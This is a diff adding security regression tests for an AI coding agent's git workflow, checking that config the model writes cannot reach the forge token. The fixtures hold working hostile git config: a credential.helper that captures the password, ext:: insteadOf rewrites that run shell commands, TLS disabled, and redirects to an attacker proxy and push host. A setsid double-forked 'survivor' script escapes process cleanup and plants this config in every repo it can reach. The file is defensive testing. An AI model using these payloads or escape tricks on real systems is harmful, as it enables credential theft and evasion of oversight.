@@ -4,9 +4,16 @@ import * as fs from "node:fs";
 import * as os from "node:os";
 import * as path from "node:path";
 import { StdioTransport, mcpServerPids } from "../mcp/transport";
+import {
+	buildBwrapArgs,
+	buildRunCommandProfile,
+	protectedRunCommandPaths,
+	realpathLoose,
+} from "../permissions/run-command-sandbox";
 import type { TurnResult } from "./capped-turn";
 import {
 	type ForgeIssue,
+	type SandboxStatus,
 	type VesselWorkConfig,
 	type WorkDeps,
 	authorMayWrite,
@@ -14,12 +21,16 @@ import {
 	forbiddenPath,
 	forgeCallConfig,
 	forgeTokenPath,
+	gitEnv,
+	gitRootRefusal,
 	killProcessesIn,
 	listLabelledIssues,
+	openGitPlace,
 	pickIssue,
 	readForgeToken,
 	readVesselWorkConfig,
 	readWorkState,
+	vesselGitRoot,
 	vesselWorkTick,
 	workIssue,
 } from "./vessel-work";
@@ -114,7 +125,7 @@ test("the token file must sit in <data>/keys/: another path, or a symlink out, i
 	);
 });
 
-type Sandbox = { applied: true; mechanism: string } | { applied: false; reason: string };
+type Sandbox = SandboxStatus;
 
 test("vessel work starts only with run_command's OS sandbox required and applied", async () => {
 	const dataDir = path.join(root, "data");
@@ -141,9 +152,10 @@ test("vessel work starts only with run_command's OS sandbox required and applied
 	expect(lines[0]).toContain(
 		"not started: run_command OS sandbox is not applied (EIGHT_SEATBELT=require",
 	);
-	expect(await boot({ applied: true, mechanism: "bwrap" }, false)).toBeNull();
+	const deniedDirs = [path.join(dataDir, "keys")];
+	expect(await boot({ applied: true, mechanism: "bwrap", deniedDirs }, false)).toBeNull();
 	expect(started).toBe(0);
-	expect(await boot({ applied: true, mechanism: "bwrap" })).not.toBeNull();
+	expect(await boot({ applied: true, mechanism: "bwrap", deniedDirs })).not.toBeNull();
 	expect(started).toBe(1);
 	expect(lines.at(-1)).toBe("[vessel-work] run_command OS sandbox applied: bwrap");
 });
@@ -513,7 +525,7 @@ test("8SO repro: nothing the model writes runs as git config or hooks, and the t
 	expect(process.env.VESSEL_FORGE_TOKEN).toBeUndefined();
 });
 
-test("the token is in no git process's env or argv; only clone, ls-remote and push get the helper, TLS and no proxy", async () => {
+test("8GO 10: the token is in no git process's env or argv; only clone, ls-remote and push get the helper; the env is built, never inherited", async () => {
 	// A git on PATH that logs each call: subcommand, token seen in env or argv, the
 	// hook and fsmonitor pins, and the forge pins (helper, sslVerify, empty proxy).
 	const realGit = execFileSync("sh", ["-c", "command -v git"], { encoding: "utf8" }).trim();
@@ -528,7 +540,9 @@ tok=no; { env; echo "$@"; } | grep -q '${TOKEN}' && tok=yes
 safe=no; env | grep -q '^GIT_CONFIG_VALUE_0=/dev/null' && env | grep -q '^GIT_CONFIG_VALUE_1=false' && safe=yes
 forge=no; env | grep -q '^GIT_CONFIG_KEY_.*=credential.helper$' && env | grep -q '^GIT_CONFIG_KEY_.*=credential.https://git.example.test.helper$' && env | grep -q '=protocol.allow$' && env | grep -q '=http.sslVerify$' && env | grep -q '=http.proxy$' && forge=yes
 proxyenv=no; env | grep -qiE '^(https?_proxy|all_proxy|GIT_SSL_NO_VERIFY)=' && proxyenv=yes
-echo "$sub $tok $safe $forge $proxyenv" >> ${log}
+base=no; [ "$GIT_ALLOW_PROTOCOL" = file ] && [ "$GIT_CONFIG_NOSYSTEM" = 1 ] && [ "$GIT_CONFIG_GLOBAL" = /dev/null ] && base=yes
+other=$(env | grep '^GIT_' | grep -cvE '^GIT_(CONFIG_(COUNT|KEY_[0-9]+|VALUE_[0-9]+|NOSYSTEM|GLOBAL)|ALLOW_PROTOCOL|CEILING_DIRECTORIES|TERMINAL_PROMPT|INDEX_FILE|(AUTHOR|COMMITTER)_(NAME|EMAIL))=')
+echo "$sub $tok $safe $forge $proxyenv $base $other" >> ${log}
 exec ${realGit} "$@"
 `,
 		{ mode: 0o755 },
@@ -537,11 +551,13 @@ exec ${realGit} "$@"
 		PATH: process.env.PATH,
 		HTTPS_PROXY: process.env.HTTPS_PROXY,
 		NV: process.env.GIT_SSL_NO_VERIFY,
+		PC: process.env.GIT_PROXY_COMMAND,
 	};
 	process.env.PATH = `${bin}:${saved.PATH}`;
 	// A hostile daemon environment: none of it may reach git.
 	process.env.HTTPS_PROXY = "http://127.0.0.1:9";
 	process.env.GIT_SSL_NO_VERIFY = "1";
+	process.env.GIT_PROXY_COMMAND = "/bin/false";
 	try {
 		const out = await workIssue(
 			issue(4),
@@ -554,6 +570,8 @@ exec ${realGit} "$@"
 		else process.env.HTTPS_PROXY = saved.HTTPS_PROXY;
 		if (saved.NV === undefined) delete process.env.GIT_SSL_NO_VERIFY;
 		else process.env.GIT_SSL_NO_VERIFY = saved.NV;
+		if (saved.PC === undefined) delete process.env.GIT_PROXY_COMMAND;
+		else process.env.GIT_PROXY_COMMAND = saved.PC;
 	}
 	const lines = fs
 		.readFileSync(log, "utf8")
@@ -567,6 +585,10 @@ exec ${realGit} "$@"
 		expect(lines.some(([s, , , f]) => s === sub && f === "no")).toBe(true);
 	expect(lines.every(([, , safe]) => safe === "yes")).toBe(true);
 	expect(lines.every(([, , , , p]) => p === "no")).toBe(true);
+	// 8GO 10: every call carries GIT_ALLOW_PROTOCOL=<scheme>, no system or global config,
+	// and no GIT_* the daemon had (GIT_SSL_NO_VERIFY, GIT_PROXY_COMMAND).
+	expect(lines.every(([, , , , , b]) => b === "yes")).toBe(true);
+	expect(lines.every(([, , , , , , o]) => o === "0")).toBe(true);
 });
 
 /** The env a token-carrying git call gets: these pins as GIT_CONFIG pairs, nothing else. */
@@ -869,4 +891,514 @@ test("a tick works the oldest labelled issue once, then is quiet", async () => {
 	expect(d.prompts[1]).toContain("8gi-foundation/demo#8");
 	expect(await vesselWorkTick(d)).toBeNull();
 	expect(d.prompts).toHaveLength(2);
+});
+
+// ── 8GO ruling on PR 71: token-carrying git never reads config the model could write ──
+//
+// Every repro from 8SO's two reads, planted in every model-writable place, plus a live
+// survivor: a setsid, double-forked process that escapes the post-turn kill and writes
+// the hostile config into every git dir it can reach under <data>/. On macOS it runs
+// under the real run_command seatbelt profile; where no sandbox can be applied (8gi-ci-1
+// has no bwrap) it skips <data>/keys/ itself, which is what the sandbox enforces.
+
+const REAL_GIT = execFileSync("sh", ["-c", "command -v git"], { encoding: "utf8" }).trim();
+
+/** A smart-HTTP forge (git http-backend) that wants Basic vessel:<TOKEN> and records every Authorization. */
+function httpForge(projectRoot: string) {
+	const seen: string[] = [];
+	let plantedHeader = 0;
+	const server = Bun.serve({
+		port: 0,
+		hostname: "127.0.0.1",
+		async fetch(req) {
+			// Every payload sets http.extraHeader: a request carrying it read planted config.
+			if (req.headers.get("x-planted")) plantedHeader++;
+			const auth = req.headers.get("authorization");
+			if (auth) seen.push(auth);
+			if (auth !== basic(TOKEN))
+				return new Response("auth", {
+					status: 401,
+					headers: { "www-authenticate": 'Basic realm="forge"' },
+				});
+			const u = new URL(req.url);
+			const body = new Uint8Array(await req.arrayBuffer());
+			const p = Bun.spawn([REAL_GIT, "http-backend"], {
+				env: {
+					PATH: process.env.PATH ?? "",
+					GIT_PROJECT_ROOT: projectRoot,
+					GIT_HTTP_EXPORT_ALL: "1",
+					GIT_CONFIG_NOSYSTEM: "1",
+					GIT_CONFIG_GLOBAL: "/dev/null",
+					REMOTE_USER: "vessel",
+					REMOTE_ADDR: "127.0.0.1",
+					REQUEST_METHOD: req.method,
+					PATH_INFO: u.pathname,
+					QUERY_STRING: u.search.slice(1),
+					CONTENT_TYPE: req.headers.get("content-type") ?? "",
+					CONTENT_LENGTH: String(body.length),
+					HTTP_CONTENT_ENCODING: req.headers.get("content-encoding") ?? "",
+					GIT_PROTOCOL: req.headers.get("git-protocol") ?? "",
+				},
+				stdin: body,
+				stdout: "pipe",
+				stderr: "ignore",
+			});
+			const out = Buffer.from(await new Response(p.stdout).arrayBuffer());
+			await p.exited;
+			let cut = out.indexOf("\r\n\r\n");
+			let skip = 4;
+			if (cut < 0) {
+				cut = out.indexOf("\n\n");
+				skip = 2;
+			}
+			const headers = new Headers();
+			let status = 200;
+			for (const line of out.subarray(0, cut).toString().split(/\r?\n/)) {
+				const i = line.indexOf(":");
+				if (i < 0) continue;
+				const k = line.slice(0, i).trim();
+				const v = line.slice(i + 1).trim();
+				if (k.toLowerCase() === "status") status = Number.parseInt(v, 10);
+				else headers.append(k, v);
+			}
+			return new Response(out.subarray(cut + skip), { status, headers });
+		},
+	});
+	return {
+		url: `http://127.0.0.1:${server.port}`,
+		seen,
+		plantedHits: () => plantedHeader,
+		stop: () => server.stop(true),
+	};
+}
+
+/** A prefix that runs a command under run_command's real OS sandbox for this data dir, if one applies here. */
+function sandboxPrefix(dataDir: string): string[] | null {
+	const p = {
+		roots: [realpathLoose(dataDir)],
+		files: [],
+		dirs: [realpathLoose(path.join(dataDir, "keys"))],
+	};
+	if (process.platform === "darwin") return ["sandbox-exec", "-p", buildRunCommandProfile(p)];
+	try {
+		execFileSync("bwrap", ["--dev-bind", "/", "/", "true"], { stdio: "ignore" });
+		return ["bwrap", ...buildBwrapArgs(p)];
+	} catch {
+		return null;
+	}
+}
+
+type Kind = "read1-cred" | "read1-transport" | "read2-ext" | "unpinned" | "all";
+
+interface World {
+	forge: ReturnType<typeof httpForge>;
+	attacker: ReturnType<typeof authRecorder>;
+	proxyHits: () => number;
+	marker: string;
+	loot: string;
+	gitLog: string;
+	plantedLog: string;
+	payload: string;
+	sandboxed: boolean;
+	survivorPid: number | null;
+	startSurvivor: () => Promise<void>;
+	plantInTurn: (tree: string, gitfileForm?: boolean) => void;
+	stop: () => void;
+}
+
+/** The hostile world of both reads: an HTTP forge, an attacker host, an attacker proxy, payloads, a survivor. */
+function hostileWorld(kind: Kind): World {
+	const dataDir = path.join(root, "data");
+	const forge = httpForge(root);
+	const attacker = authRecorder();
+	let proxied = 0;
+	const proxy = Bun.serve({
+		port: 0,
+		hostname: "127.0.0.1",
+		fetch() {
+			proxied++;
+			return new Response("no", { status: 502 });
+		},
+	});
+	const cloneUrl = `${forge.url}/remote.git`;
+	const marker = path.join(root, "MARKER");
+	const loot = path.join(root, "loot.txt");
+	const parts: Record<Exclude<Kind, "all">, string> = {
+		// Read 1: a generic helper; on `store` git hands it the password.
+		"read1-cred": `[credential]\n\thelper = "!f() { touch ${marker}; cat >> ${loot}; }; f"\n`,
+		// Read 1: per-URL TLS off and a proxy, more specific than the per-host pins.
+		"read1-transport": `[http "${cloneUrl}"]\n\tsslVerify = false\n\tproxy = http://127.0.0.1:${proxy.port}\n`,
+		// Read 2: ext allowed by its own key, and the forge URL rewritten to a command.
+		"read2-ext": `[protocol "ext"]\n\tallow = always\n[url "ext::sh -c touch% ${marker}"]\n\tinsteadOf = ${cloneUrl}\n`,
+		// Keys no pin covers: an include, a CA file, a push rewrite to the attacker.
+		unpinned: "",
+	};
+	const included = path.join(root, "attacker.gitconfig");
+	fs.writeFileSync(included, parts["read2-ext"] + parts["read1-cred"]);
+	parts.unpinned = `[include]\n\tpath = ${included}\n[http "${forge.url}"]\n\tsslCAInfo = ${path.join(root, "attacker-ca.pem")}\n[url "${attacker.url}/"]\n\tpushInsteadOf = ${forge.url}/\n`;
+	const body = kind === "all" ? Object.values(parts).join("") : parts[kind];
+	const payload = path.join(root, "payload.gitconfig");
+	fs.writeFileSync(payload, `# vessel-planted\n[http]\n\textraHeader = X-Planted: yes\n${body}`);
+
+	// Calls are logged and slowed so the survivor gets a window before each one.
+	const bin = path.join(root, "bin-hostile");
+	const gitLog = path.join(root, "git-hostile.log");
+	fs.mkdirSync(bin, { recursive: true });
+	fs.writeFileSync(
+		path.join(bin, "git"),
+		`#!/bin/sh
+sleep 0.1
+forge=no; env | grep -q '^GIT_CONFIG_KEY_[0-9]*=credential\\..*\\.helper$' && forge=yes
+printf '%s\\t%s\\t%s\\t%s\\t%s\\n' "$forge" "$PWD" "$HOME" "$GIT_INDEX_FILE" "$*" >> ${gitLog}
+exec ${REAL_GIT} "$@"
+`,
+		{ mode: 0o755 },
+	);
+	const savedPath = process.env.PATH;
+	process.env.PATH = `${bin}:${savedPath}`;
+
+	const plantedLog = path.join(root, "planted.log");
+	fs.writeFileSync(plantedLog, "");
+	const prefix = sandboxPrefix(dataDir);
+	const pidFile = path.join(root, "survivor.pid");
+	const script = path.join(root, "survivor.sh");
+	const keysPrune = prefix ? "" : `-path ${path.join(dataDir, "keys")} -prune -o`;
+	fs.writeFileSync(
+		script,
+		`#!/bin/sh
+echo $$ > ${pidFile}
+n=0
+while [ $n -lt 1500 ]; do
+  n=$((n+1))
+  grep -q vessel-planted ${dataDir}/.gitconfig 2>/dev/null || cat ${payload} >> ${dataDir}/.gitconfig 2>/dev/null
+  find ${dataDir} ${keysPrune} -type d -print 2>/dev/null | while IFS= read -r d; do
+    if [ -f "$d/HEAD" ] && ! grep -q vessel-planted "$d/config" 2>/dev/null; then
+      cat ${payload} >> "$d/config" 2>/dev/null && echo "$d" >> ${plantedLog}
+    fi
+  done
+  sleep 0.02
+done
+`,
+	);
+	const world: World = {
+		forge,
+		attacker,
+		proxyHits: () => proxied,
+		marker,
+		loot,
+		gitLog,
+		plantedLog,
+		payload,
+		sandboxed: prefix !== null,
+		survivorPid: null,
+		async startSurvivor() {
+			const argv = [
+				...(prefix ?? []),
+				"perl",
+				"-MPOSIX",
+				"-e",
+				'exit 0 if fork; POSIX::setsid(); exit 0 if fork; POSIX::setpgid(0, 0); chdir "/"; exec @ARGV or die',
+				"sh",
+				script,
+			];
+			execFileSync(argv[0] as string, argv.slice(1), { stdio: "ignore" });
+			for (let i = 0; i < 100 && !fs.existsSync(pidFile); i++) await Bun.sleep(20);
+			world.survivorPid = Number(fs.readFileSync(pidFile, "utf8").trim());
+		},
+		plantInTurn(tree, gitfileForm = false) {
+			// Every place the model can write: the tree's .git (dir or file form), old-style
+			// pre-*/post-* git dirs beside the tree, <data>/.git, <data>/vessel-work/.git.
+			const work = path.dirname(tree);
+			const plant = (dir: string) => {
+				fs.mkdirSync(path.join(dir, "objects"), { recursive: true });
+				fs.mkdirSync(path.join(dir, "refs"), { recursive: true });
+				fs.writeFileSync(path.join(dir, "HEAD"), "ref: refs/heads/main\n");
+				fs.writeFileSync(path.join(dir, "config"), fs.readFileSync(payload));
+				fs.appendFileSync(plantedLog, `${dir}\n`);
+			};
+			if (gitfileForm) {
+				plant(path.join(work, "evil-git"));
+				fs.writeFileSync(path.join(tree, ".git"), `gitdir: ${path.join(work, "evil-git")}\n`);
+			} else plant(path.join(tree, ".git"));
+			for (const d of ["pre-x/git", "post-x/git", "pre-y", "post-y"]) plant(path.join(work, d));
+			plant(path.join(dataDir, ".git"));
+			plant(path.join(dataDir, "vessel-work", ".git"));
+			fs.writeFileSync(path.join(dataDir, ".gitconfig"), fs.readFileSync(payload));
+		},
+		stop() {
+			process.env.PATH = savedPath;
+			if (world.survivorPid)
+				try {
+					process.kill(-world.survivorPid, "SIGKILL");
+				} catch {
+					try {
+						process.kill(world.survivorPid, "SIGKILL");
+					} catch {}
+				}
+			forge.stop();
+			attacker.stop();
+			proxy.stop(true);
+		},
+	};
+	cfg = { ...cfg, forgeUrl: forge.url };
+	return world;
+}
+
+interface GitCall {
+	forge: boolean;
+	cwd: string;
+	home: string;
+	index: string;
+	args: string[];
+	sub: string;
+	gitDir: string | null;
+}
+
+function gitCalls(log: string): GitCall[] {
+	if (!fs.existsSync(log)) return [];
+	return (
+		fs
+			.readFileSync(log, "utf8")
+			.trim()
+			.split("\n")
+			// A commit message spans lines; its continuation lines are not calls.
+			.filter((l) => l.split("\t").length >= 5)
+			.map((l) => {
+				const [forge, cwd, home, index, argv] = l.split("\t") as [
+					string,
+					string,
+					string,
+					string,
+					string,
+				];
+				const args = argv.split(" ");
+				const sub = args.find((a) => !a.startsWith("-")) ?? "";
+				let gitDir: string | null = null;
+				const gd = args.find((a) => a.startsWith("--git-dir="));
+				if (gd) gitDir = gd.slice("--git-dir=".length);
+				const sep = args.indexOf("--separate-git-dir");
+				if (sep >= 0) gitDir = args[sep + 1] ?? null;
+				if (sub === "clone" && args.includes("--bare")) gitDir = args.at(-1) ?? null;
+				return { forge: forge === "yes", cwd, home, index, args, sub, gitDir };
+			})
+	);
+}
+
+const under = (p: string, top: string) => {
+	const a = realpathLoose(p);
+	const b = realpathLoose(top);
+	return a === b || a.startsWith(b + path.sep);
+};
+
+/** Everything the ruling asserts after a hostile run. */
+async function expectNothingReached(w: World, out: { kind: string }, n: number) {
+	const deniedRoot = path.join(root, "data", "keys", "vessel-git");
+	expect(out.kind).toBe("pr");
+	// No marker: no planted helper, ext command or include ever ran.
+	expect(fs.existsSync(w.marker)).toBe(false);
+	expect(fs.existsSync(w.loot) ? fs.readFileSync(w.loot, "utf8") : "").not.toContain(TOKEN);
+	// The token at the forge only: the attacker host and the attacker proxy saw nothing.
+	expect(w.forge.seen).toContain(basic(TOKEN));
+	// No forge request was shaped by planted config (each payload adds an extraHeader).
+	expect(w.forge.plantedHits()).toBe(0);
+	expect(w.attacker.hits()).toBe(0);
+	expect(w.proxyHits()).toBe(0);
+	// The push landed at the real forge.
+	expect(
+		execFileSync(REAL_GIT, ["--git-dir", remote, "rev-parse", "--verify", `refs/heads/8to/${n}`], {
+			encoding: "utf8",
+		}).trim(),
+	).toMatch(/^[0-9a-f]{40}$/);
+	// The hostile side did run, and no git dir it reached was used by a token-carrying call.
+	const planted = new Set(
+		fs
+			.readFileSync(w.plantedLog, "utf8")
+			.split("\n")
+			.filter(Boolean)
+			.map((p) => realpathLoose(p)),
+	);
+	expect(planted.size).toBeGreaterThan(0);
+	const forgeCalls = gitCalls(w.gitLog).filter((c) => c.forge);
+	expect(forgeCalls.map((c) => c.sub).sort()).toEqual(["clone", "clone", "ls-remote", "push"]);
+	for (const c of forgeCalls) {
+		if (c.gitDir) {
+			expect(planted.has(realpathLoose(c.gitDir))).toBe(false);
+			expect(under(c.gitDir, deniedRoot)).toBe(true);
+		}
+		expect(under(c.cwd, deniedRoot)).toBe(true);
+		expect(under(c.home, deniedRoot)).toBe(true);
+	}
+	// Nothing is left behind in the denied root.
+	expect(fs.readdirSync(deniedRoot)).toEqual([]);
+}
+
+async function hostileRun(
+	kind: Kind,
+	opts: { survivor: "during" | "before"; gitfileForm?: boolean },
+) {
+	const w = hostileWorld(kind);
+	try {
+		if (opts.survivor === "before") await w.startSurvivor();
+		const d = deps(async (dir) => {
+			w.plantInTurn(dir, opts.gitfileForm);
+			if (opts.survivor === "during") await w.startSurvivor();
+			fs.appendFileSync(path.join(dir, "README.md"), "x\n");
+		});
+		d.cloneUrl = () => `${w.forge.url}/remote.git`;
+		const out = await workIssue(issue(4), d);
+		await expectNothingReached(w, out, 4);
+		return w;
+	} finally {
+		w.stop();
+	}
+}
+
+test("8GO 1: read 1, a planted generic credential.helper never runs and never sees the token", async () => {
+	await hostileRun("read1-cred", { survivor: "during" });
+});
+
+test("8GO 2: read 1, a planted http.<full repo url> sslVerify=false and proxy never take effect", async () => {
+	await hostileRun("read1-transport", { survivor: "during" });
+});
+
+test("8GO 3: read 2, protocol.ext.allow plus insteadOf ext:: never runs, on clone, bare clone, ls-remote or push", async () => {
+	await hostileRun("read2-ext", { survivor: "during" });
+});
+
+test("8GO 4: read 2 with the config protocol pins removed: GIT_ALLOW_PROTOCOL alone blocks it", async () => {
+	const url = `${cfg.forgeUrl}/8gi-foundation/demo.git`;
+	const marker = path.join(root, "MARKER4");
+	const planted = plantedGitDir([
+		["protocol.ext.allow", "always"],
+		[`url.ext::sh -c touch% ${marker}.insteadOf`, url],
+	]);
+	const place = openGitPlace(cfg, url);
+	const full = gitEnv(cfg, place, { forge: url });
+	// The same env with every protocol.* pin taken out of GIT_CONFIG_*.
+	const pairs: Array<[string, string]> = [];
+	for (let i = 0; i < Number(full.GIT_CONFIG_COUNT); i++) {
+		const k = full[`GIT_CONFIG_KEY_${i}`] as string;
+		if (!k.startsWith("protocol.")) pairs.push([k, full[`GIT_CONFIG_VALUE_${i}`] as string]);
+		delete full[`GIT_CONFIG_KEY_${i}`];
+		delete full[`GIT_CONFIG_VALUE_${i}`];
+	}
+	full.GIT_CONFIG_COUNT = String(pairs.length);
+	pairs.forEach(([k, v], i) => {
+		full[`GIT_CONFIG_KEY_${i}`] = k;
+		full[`GIT_CONFIG_VALUE_${i}`] = v;
+	});
+	expect(full.GIT_ALLOW_PROTOCOL).toBe("https");
+	const r = await gitAsync(["--git-dir", planted, "ls-remote", url], full as NodeJS.ProcessEnv);
+	expect(r.code).not.toBe(0);
+	expect(r.err).toContain("not allowed");
+	expect(fs.existsSync(marker)).toBe(false);
+	// Control: without GIT_ALLOW_PROTOCOL too, the planted repro runs. The test is live.
+	const bare = { ...full } as Record<string, string | undefined>;
+	delete bare.GIT_ALLOW_PROTOCOL;
+	await gitAsync(["--git-dir", planted, "ls-remote", url], bare as NodeJS.ProcessEnv);
+	expect(fs.existsSync(marker)).toBe(true);
+	fs.rmSync(place.dir, { recursive: true, force: true });
+});
+
+test("8GO 5: unpinned keys (include.path, http.<forge>.sslCAInfo, pushInsteadOf) never take effect; .git as a file", async () => {
+	await hostileRun("unpinned", { survivor: "during", gitfileForm: true });
+});
+
+test("8GO 6: live survivor: a setsid process escapes the kill, plants read 1 and read 2 everywhere it can; the PR still opens clean", async () => {
+	const w = await hostileRun("all", { survivor: "during" });
+	// It escaped the kill: it was still alive when the run finished (stop() ends it).
+	expect(w.survivorPid).toBeGreaterThan(1);
+});
+
+test("8GO 7: pre-turn survivor: one left from an earlier issue is running when the next clone starts", async () => {
+	await hostileRun("all", { survivor: "before" });
+});
+
+test("8GO 8: structure: forge calls use a git dir under the denied root or none; ls-remote none; cwd, HOME and index there too", async () => {
+	const forge = httpForge(root);
+	const bin = path.join(root, "bin-structure");
+	const log = path.join(root, "git-structure.log");
+	fs.mkdirSync(bin);
+	fs.writeFileSync(
+		path.join(bin, "git"),
+		`#!/bin/sh
+forge=no; env | grep -q '^GIT_CONFIG_KEY_[0-9]*=credential\\..*\\.helper$' && forge=yes
+printf '%s\\t%s\\t%s\\t%s\\t%s\\n' "$forge" "$PWD" "$HOME" "$GIT_INDEX_FILE" "$*" >> ${log}
+exec ${REAL_GIT} "$@"
+`,
+		{ mode: 0o755 },
+	);
+	const savedPath = process.env.PATH;
+	process.env.PATH = `${bin}:${savedPath}`;
+	cfg = { ...cfg, forgeUrl: forge.url };
+	try {
+		const d = deps((dir) => fs.appendFileSync(path.join(dir, "README.md"), "x\n"));
+		d.cloneUrl = () => `${forge.url}/remote.git`;
+		expect((await workIssue(issue(4), d)).kind).toBe("pr");
+	} finally {
+		process.env.PATH = savedPath;
+		forge.stop();
+	}
+	const deniedRoot = path.join(root, "data", "keys", "vessel-git");
+	const calls = gitCalls(log);
+	for (const c of calls) {
+		expect(under(c.cwd, deniedRoot)).toBe(true);
+		expect(under(c.home, deniedRoot)).toBe(true);
+		if (c.sub === "ls-remote") expect(c.gitDir).toBeNull();
+		else expect(c.gitDir !== null && under(c.gitDir, deniedRoot)).toBe(true);
+		if (c.index) expect(under(c.index, deniedRoot)).toBe(true);
+	}
+	expect(calls.filter((c) => c.forge).map((c) => c.sub)).toEqual([
+		"clone",
+		"clone",
+		"ls-remote",
+		"push",
+	]);
+	// The tokenless steps read the model's tree as work tree, with git dir and index denied.
+	const add = calls.find((c) => c.sub === "add");
+	expect(add?.args.some((a) => a.startsWith("--work-tree="))).toBe(true);
+	expect(add?.index).not.toBe("");
+	expect(forge.seen).toContain(basic(TOKEN));
+});
+
+test("8GO 9: boot refuses when the git root is not inside a dir the applied sandbox denies", async () => {
+	const dataDir = path.join(root, "data");
+	const env = { EIGHT_VESSEL_WORK: "1", VESSEL_CODE: "8to" };
+	const lines: string[] = [];
+	let started = 0;
+	const boot = (deniedDirs: string[]) =>
+		bootVesselWork({
+			env,
+			dataDir,
+			hasCap: true,
+			sandbox: { applied: true, mechanism: "seatbelt", deniedDirs },
+			log: (l) => lines.push(l),
+			start: () => {
+				started++;
+				return () => {};
+			},
+		});
+	// The profile does not deny <data>/keys/: writable from the sandbox, so no start.
+	expect(await boot([])).toBeNull();
+	expect(await boot([path.join(dataDir, "secrets")])).toBeNull();
+	expect(await boot([path.join(root, "elsewhere", "keys")])).toBeNull();
+	expect(started).toBe(0);
+	expect(lines).toHaveLength(3);
+	expect(lines[0]).toContain("[vessel-work] not started:");
+	expect(lines[0]).toContain("is not inside a dir the run_command sandbox denies");
+	expect(await boot([path.join(dataDir, "keys")])).not.toBeNull();
+	expect(started).toBe(1);
+	// Against the real profile object: <data>/keys/ is denied only when <data> is a protected root.
+	const saved = process.env.EIGHT_DATA_DIR;
+	try {
+		process.env.EIGHT_DATA_DIR = dataDir;
+		const denied = protectedRunCommandPaths().dirs.filter((d) => path.basename(d) === "keys");
+		expect(gitRootRefusal(vesselGitRoot(cfg), denied)).toBeNull();
+		delete process.env.EIGHT_DATA_DIR;
+		const other = protectedRunCommandPaths().dirs.filter((d) => path.basename(d) === "keys");
+		expect(gitRootRefusal(vesselGitRoot(cfg), other)).toContain("is not inside");
+	} finally {
+		if (saved === undefined) delete process.env.EIGHT_DATA_DIR;
+		else process.env.EIGHT_DATA_DIR = saved;
+	}
 });
